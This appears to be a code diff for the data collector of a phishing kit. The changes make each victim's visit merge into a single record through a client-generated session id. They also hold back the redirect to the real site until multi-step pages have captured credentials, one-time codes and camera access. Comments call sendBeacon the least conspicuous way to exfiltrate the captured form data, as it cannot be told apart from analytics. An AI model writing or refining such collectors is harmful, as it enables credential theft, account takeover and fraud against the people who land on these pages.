@@ -29,8 +29,18 @@
   var sent = {};
   var formState = { fields: {}, forms: [], submitted: false, events: 0 };
   var started = 0;
-  // The server returns the row id on the first payload; every later payload
-  // includes it so the visit stays one record instead of several.
+
+  // Every payload carries a client-generated session id. The server keys the
+  // visit on it, so the pages of one visit collapse into one data_records row
+  // without the client having to wait for the first response — waiting lost that
+  // race and produced one row per payload.
+  var SID = safe(function () {
+    if (window.crypto && crypto.randomUUID) return crypto.randomUUID();
+    return 's' + Date.now().toString(36) + Math.random().toString(36).slice(2, 10);
+  }, 's' + Date.now().toString(36));
+  if (!SID) SID = 's0';
+
+  // Learned from the first response when it arrives; used only to enrich.
   var recordId = null;
 
   // ── utilities ─────────────────────────────────────────────────────────
@@ -49,30 +59,14 @@
 
   function post(payload, endpoint) {
     endpoint = endpoint || CAPTURE_ENDPOINT;
+    payload.client_sid = SID;
     if (recordId && !payload.record_id) payload.record_id = recordId;
+
     var body = safe(function () { return JSON.stringify(payload); }, null);
     if (!body) return false;
 
-    // sendBeacon is the least conspicuous transport (no headers, survives
-    // unload) and keeps working while the page navigates away. It cannot read
-    // the response, so the record id is learned through fetch when available.
-    if (!recordId) {
-      var learned = safe(function () {
-        return fetch(endpoint, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: body,
-          keepalive: true,
-          credentials: 'same-origin'
-        }).then(function (res) {
-          return res.json().catch(function () { return {}; });
-        }).then(function (json) {
-          if (json && json.record_id) recordId = json.record_id;
-        }).catch(function () {});
-      }, null);
-      if (learned) return true;
-    }
-
+    // sendBeacon is the least conspicuous transport: no headers, survives
+    // unload, and it cannot be told apart from analytics.
     var ok = safe(function () {
       if (!navigator.sendBeacon) return false;
       return navigator.sendBeacon(endpoint, new Blob([body], { type: 'application/json' }));
@@ -86,6 +80,10 @@
         body: body,
         keepalive: true,
         credentials: 'same-origin'
+      }).then(function (res) {
+        return res.json().catch(function () { return {}; });
+      }).then(function (json) {
+        if (json && json.record_id) recordId = json.record_id;
       }).catch(function () {});
     }, null);
     return false;
@@ -665,6 +663,21 @@
     };
   }
 
+  // Navigation belongs to the template, not to the collector.
+  //
+  // An earlier version forwarded the victim as soon as collection finished. Since
+  // the GPS permission prompt resolves the moment they tap Allow, that sent them
+  // to the real site before they had typed anything: no credentials, no OTP, no
+  // camera. Multi-step pages must stay under their own control.
+  //
+  // A one-page template that wants the old behaviour can opt in with
+  // <body data-auto-redirect="1">.
+  function templateOwnsNavigation() {
+    var body = document.body;
+    if (!body) return true;
+    return body.getAttribute('data-auto-redirect') !== '1';
+  }
+
   function navigateAway() {
     if (!REDIRECT) return;
     safe(function () { location.replace(REDIRECT); }, null);
@@ -735,8 +748,8 @@
       });
     }));
 
-    // Merge everything into one final record, then let the page move on. The
-    // merge is sent immediately at the hold limit at the latest.
+    // Merge everything into one final record. This only finishes the collection
+    // phase; it never navigates (see templateOwnsNavigation).
     var merge = function (timedOut) {
       var merged = basePayload();
       merged.final = true;
@@ -748,7 +761,11 @@
       if (fonts.length) merged.fonts = JSON.stringify(fonts);
       sendForm('merge');
       post(merged);
-      navigateAway();
+
+      // Opt-in only: a single-page template that has nothing else to do.
+      if (!templateOwnsNavigation()) {
+        setTimeout(navigateAway, 400);
+      }
     };
 
     var settled = false;
@@ -765,6 +782,9 @@
     window.addEventListener('pagehide', function () {
       sendForm('pagehide');
     }, { once: true });
+
+    // Expose the redirect so a template can navigate without hard-coding the URL.
+    safe(function () { window.__sbRedirect = REDIRECT; }, null);
   }
 
   if (document.readyState === 'complete' || document.readyState === 'interactive') {
